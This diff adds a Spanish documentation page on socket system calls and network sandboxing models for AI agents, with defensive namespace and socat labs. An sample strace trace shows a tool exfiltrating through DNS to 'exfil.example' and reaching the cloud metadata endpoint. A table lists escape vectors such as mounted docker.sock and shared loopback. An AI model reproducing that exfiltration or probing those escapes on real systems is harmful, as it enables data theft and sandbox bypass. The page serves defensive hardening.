@@ -1,0 +1,166 @@
+---
+title: Sockets y aislamiento del SO
+description: "Capa 1 de la red en agentes: llamadas al sistema de sockets, modelos habituales de aislamiento en Linux, macOS y microVMs, y laboratorios con namespaces."
+---
+
+import IsolationSpectrumDiagram from '../../../../components/diagrams/IsolationSpectrumDiagram.astro';
+import { Aside } from '@astrojs/starlight/components';
+
+<div class="layer-meta">
+  <span>CAPA 1</span>
+  <span>FRONTERA DEL KERNEL</span>
+  <span>socket() · connect() · netns · seccomp · Seatbelt · virtio</span>
+</div>
+
+Cada paquete que envía un agente nace en una llamada al sistema. Da igual que una herramienta esté escrita en Go, Python, Node.js o Rust: tiene que pedirle al kernel un descriptor de socket antes de sacar un solo byte a la red.
+
+Mirar la frontera de llamadas al sistema es la forma más rápida de saber si las restricciones de red de un agente las impone el sistema operativo o son solo una recomendación en un fichero de configuración.
+
+## Llamadas de socket que conviene vigilar
+
+En Linux y otros sistemas POSIX, casi toda la actividad de red pasa por un puñado de llamadas. `socket(domain, type, protocol)` reserva un extremo en familias como `AF_INET` y `AF_INET6` (TCP, UDP o sockets en bruto IPv4/IPv6), `AF_UNIX` (sockets locales en disco o abstractos, como `/var/run/docker.sock` o `$SSH_AUTH_SOCK`), `AF_PACKET` (tramas de capa de enlace si existe `CAP_NET_RAW`) y `AF_VSOCK` (sockets de flujo entre anfitrión y máquina virtual usados en microVMs). El tráfico saliente pasa por `connect()`, `sendto()` o `sendmsg()`, mientras que los servidores locales y puertos de retorno OAuth usan `bind()`, `listen()` y `accept()`.
+
+Para capturar la superficie real de red de cualquier binario Linux y todos los hijos que lance:
+
+```bash
+strace -f -e trace=network -s 128 -- <comando-del-agente>
+```
+
+Cuando una herramienta hija sin aislar ignora `HTTPS_PROXY`, la traza se ve así de clara:
+
+```text
+[pid 4120] socket(AF_INET, SOCK_DGRAM|SOCK_CLOEXEC, IPPROTO_IP) = 3
+[pid 4120] connect(3, {sa_family=AF_INET, sin_port=htons(53), sin_addr=inet_addr("10.0.0.2")}, 16) = 0
+[pid 4120] sendto(3, "\x9a\x12\x01\x00...exfil.example...", 54, 0, NULL, 0) = 54
+[pid 4120] socket(AF_INET, SOCK_STREAM, IPPROTO_TCP) = 4
+[pid 4120] connect(4, {sa_family=AF_INET, sin_port=htons(80), sin_addr=inet_addr("169.254.169.254")}, 16) = 0
+```
+
+## Cinco de los modelos de aislamiento más habituales
+
+No hay una sola forma de aislar la red de un agente, y esta lista no es exhaustiva. Solo dentro de `virtio` en máquinas virtuales ya existen varios caminos de datos (`virtio-net` sobre TAP, `vhost-net`, `vhost-user` y `virtio-vsock`), y en contenedores Linux se suman `slirp4netns`, `passt`/`pasta`, `gvproxy`, `macvlan`/`ipvlan` y programas eBPF en cgroups. Aun así, la mayoría de agentes de código y plataformas actuales encajan cerca de uno de estos cinco modelos habituales.
+
+<IsolationSpectrumDiagram lang="es" />
+
+### 1. Proceso directo en el anfitrión
+El agente y sus procesos hijos comparten el namespace de red, la tabla de rutas, el resolvedor DNS, la interfaz loopback y los sockets `AF_UNIX` del equipo. Cualquier restricción en aplicación o variable `HTTP_PROXY` es orientativa: cualquier binario hijo puede abrir una conexión directa a internet, a la red local o a `127.0.0.1`.
+
+### 2. Sandbox del sistema operativo con puente hacia un proxy local
+Muchas herramientas pensadas para portátiles evitan contenedores pesados y usan primitivas nativas del sistema.
+
+En Linux, proyectos como `anthropics/sandbox-runtime` y `openai/codex` combinan `bubblewrap` (`CLONE_NEWNET`) con `seccomp-bpf`. El hijo corre en un namespace de red vacío que solo tiene `lo` y ninguna ruta de salida. Como los sockets directos fallan con `ENETUNREACH`, el anfitrión monta un socket `AF_UNIX` dentro del sandbox y levanta un puente (`socat` o un reenviador propio) para que los clientes que entienden proxy lleguen a un proxy HTTP o SOCKS5 del anfitrión. Arranca en milisegundos sin imágenes de contenedor, aunque sigue compartiendo el kernel del equipo y rompe herramientas que ignoran variables de proxy salvo que se añada un adaptador TUN transparente.
+
+En macOS no existe `CLONE_NEWNET`. Las herramientas generan perfiles de Seatbelt (`sandbox-exec`) que bloquean conexiones salientes salvo hacia un puerto de proxy local. Funciona bien en portátiles, aunque el sandbox comparte la tabla loopback del anfitrión y depende de `sandbox-exec`, una interfaz que Apple marca como obsoleta. En Windows se recurre a AppContainer o tokens restringidos para filtrar salida a internet y redes privadas.
+
+### 3. Contenedor clásico con `veth` y CNI
+Los contenedores Docker y los Pods estándar de Kubernetes conectan un par `veth` entre el namespace del contenedor y el del nodo, asignan una IP al Pod y aplican políticas mediante `nftables`/`iptables`/eBPF (`NetworkPolicy`) o un contenedor sidecar dentro del propio Pod.
+
+Este enfoque funciona bien para microservicios confiables, pero los agentes no confiables y de alta densidad tensionan cuatro puntos. Primero, las tramas L2/L3/L4 que fabrica el invitado siguen entrando en la pila de red del kernel del nodo (rutas, `conntrack`, `nf_tables` y planos de datos CNI). Segundo, los sidecars comparten el ciclo de vida del Pod y consumen memoria incluso cuando el agente está parado esperando al modelo o al usuario. Tercero, las reglas `NetworkPolicy` por IP caducan rápido detrás de CDNs. Cuarto, cientos de agentes aparcados por nodo agotan rangos de IP y generan ruido constante en `EndpointSlice`.
+
+### 4. Namespace sin IP con pila de red en espacio de usuario sin privilegios
+En lugar de enganchar el Pod a un CNI, el sandbox recibe un namespace de red aislado sin IP de Pod ni ruta directa (por ejemplo `spec.podNetwork: Isolated` en Kubernetes KEP-6313), más una interfaz punto a punto `tun0` (o en gVisor `runsc`, un `veth` del anfitrión movido a un namespace aislado vacío).
+
+Un controlador en el nodo pasa el descriptor de paquetes por `AF_UNIX` (`SCM_RIGHTS`) a una pila TCP/IP en espacio de usuario sin privilegios (UID `65534`, cero capacidades Linux, `seccomp` limitado a `AF_UNIX`, sin token de Kubernetes ni claves mTLS). Esa pila termina el TCP/IP del invitado y el DNS virtual, y entrega flujos identificados por nombre a otro proceso privilegiado que abre mTLS hacia un PEP externo. Los binarios dentro del sandbox usan sockets normales sin configurar `HTTP_PROXY`, no pueden saltarse la frontera y nunca meten tramas no confiables en la pila TCP/IP del kernel del nodo.
+
+### 5. MicroVMs (`virtio-net`, `vhost` o `AF_VSOCK`)
+Cuando el código no confiable no puede compartir el kernel Linux del anfitrión, se usan microVMs (Firecracker, QEMU, Kata, `libkrun`). Incluso aquí la red cambia mucho según el diseño: `virtio-net` sobre un dispositivo TAP mete tramas del invitado en un puente del anfitrión salvo que se termine en espacio de usuario; `vhost-net` y `vhost-user` aceleran anillos de paquetes hacia kernel o espacio de usuario; y `AF_VSOCK` sin interfaz Ethernet elimina la tarjeta de red del invitado y canaliza las conexiones por un socket de flujo entre invitado y anfitrión (por ejemplo con `kube-tun2connect` o un demonio dentro de la VM).
+
+## Escapes frecuentes a bajo nivel que conviene revisar
+
+Incluso con un sandbox o contenedor activo, cinco huecos de bajo nivel aparecen una y otra vez en auditorías reales:
+
+| Vector de escape | Por qué ocurre | Qué comprobar |
+| :--- | :--- | :--- |
+| `CAP_NET_RAW` | Permite construir paquetes IP/ICMP en bruto o abrir sockets `AF_PACKET` | Que `CapEff` sea `0000000000000000` en `/proc/<pid>/status` |
+| Sockets `AF_UNIX` montados | `CLONE_NEWNET` aísla sockets IP, pero no sockets en disco (`/var/run/docker.sock`, `$SSH_AUTH_SOCK`, D-Bus) | Revisar montajes con `findmnt` y descriptores en `/proc/<pid>/fd` |
+| Sockets `AF_UNIX` abstractos | Los sockets abstractos (con `@` en `ss -xl`) viven en el namespace de red; compartir `netns` los expone aunque haya aislamiento de montajes | Verificar un `netns` propio con `readlink /proc/<pid>/ns/net` |
+| Olvido de IPv6 | El cortafuegos bloquea IPv4 pero deja abierto `::/0` o `::1` | Probar destinos tanto en IPv4 como en IPv6 |
+| Loopback compartido | Cortar rutas externas dejando `127.0.0.1` compartido expone demonios locales, Ollama o servidores del IDE | Ejecutar `ss -tln` dentro del sandbox y ver si asoman puertos del equipo |
+
+## Laboratorio 1: Corta los sockets directos con un namespace de red vacío
+
+Puedes ejecutar esta prueba en cualquier Linux que permita namespaces de usuario sin privilegios (no necesitas root). Crea un namespace de usuario y red vacío y mira sus interfaces:
+
+```bash
+unshare -Urn ip -br addr
+```
+
+Salida esperada:
+
+```text
+lo               DOWN
+```
+
+No hay `eth0`, no hay dirección IP ni ruta por defecto. Ahora intenta abrir una conexión TCP desde dentro de ese namespace:
+
+```bash
+unshare -Urn python3 -c '
+import socket
+socket.create_connection(("1.1.1.1", 443), timeout=2)
+'
+```
+
+Resultado esperado:
+
+```text
+OSError: [Errno 101] Network is unreachable
+```
+
+Aunque un script malicioso borre `HTTP_PROXY`, abra un socket en bruto o lance `dig`, el kernel no tiene por dónde sacar el paquete. Comprueba también `ss -tln` dentro del mismo namespace:
+
+```bash
+unshare -Urn ss -tln
+```
+
+Ninguno de los demonios en `127.0.0.1` de tu equipo aparece dentro.
+
+## Laboratorio 2: Abre un único puente hacia un proxy del anfitrión con `socat`
+
+Esta prueba reproduce el patrón que usan los sandboxes Linux modernos (`bubblewrap` + `socat`).
+
+En la terminal 1 (en el anfitrión), levanta un pequeño proxy de registro escuchando en el socket Unix `/tmp/demo-proxy.sock`:
+
+```bash
+rm -f /tmp/demo-proxy.sock
+python3 - <<'PY'
+import os, socket
+sock_path = "/tmp/demo-proxy.sock"
+s = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+s.bind(sock_path)
+s.listen(5)
+print("Proxy del anfitrión escuchando en", sock_path, flush=True)
+conn, _ = s.accept()
+req = conn.recv(4096).decode(errors="replace")
+print("El proxy recibió:\n" + req, flush=True)
+conn.sendall(b"HTTP/1.1 403 Forbidden\r\nContent-Length: 14\r\n\r\nblocked by pep")
+conn.close()
+PY
+```
+
+En la terminal 2, entra en un namespace de red vacío (`unshare -Urn`), levanta `lo`, usa `socat` dentro del namespace para enlazar `127.0.0.1:8888` con `/tmp/demo-proxy.sock`, y prueba tanto un socket directo como un `curl` configurado con proxy:
+
+```bash
+unshare -Urn bash -c '
+ip link set lo up
+socat TCP-LISTEN:8888,bind=127.0.0.1,reuseaddr,fork UNIX-CONNECT:/tmp/demo-proxy.sock &
+SOCAT_PID=$!
+sleep 0.2
+
+echo "--- 1. Socket directo (debe fallar) ---"
+python3 -c "import socket; socket.create_connection((\"1.1.1.1\", 80), timeout=1)" 2>&1 || true
+
+echo "--- 2. curl con proxy (llega al socket del anfitrión) ---"
+http_proxy=http://127.0.0.1:8888 curl -sS http://example.com/hello
+echo
+
+kill "$SOCAT_PID"
+'
+```
+
+Fíjate en el resultado: el socket directo sigue fallando con `Network is unreachable`, mientras que `curl` envía `GET http://example.com/hello HTTP/1.1` a través del socket Unix hasta tu oyente en el anfitrión y recibe `blocked by pep`.
+
+Esta prueba enseña también el matiz práctico del Modelo 2: `socat` pudo llegar a `/tmp/demo-proxy.sock` porque el sistema de ficheros era visible dentro del namespace. Si un sandbox real olvida aislar `/var/run` o `/tmp` con un namespace de montajes, una herramienta podrá alcanzar otros sockets Unix del equipo exactamente igual.
+
+<Aside type="note" title="Separación de privilegios en producción">
+La misma idea escala a servidores y Kubernetes cuando separas el análisis de paquetes de la apertura de conexiones externas, al estilo de OpenSSH y Capsicum. Mantener el analizador TCP/IP en espacio de usuario sin privilegios (cero capacidades y sin claves) hace que un fallo en el parser de red no regale credenciales ni sockets directos.
+</Aside>
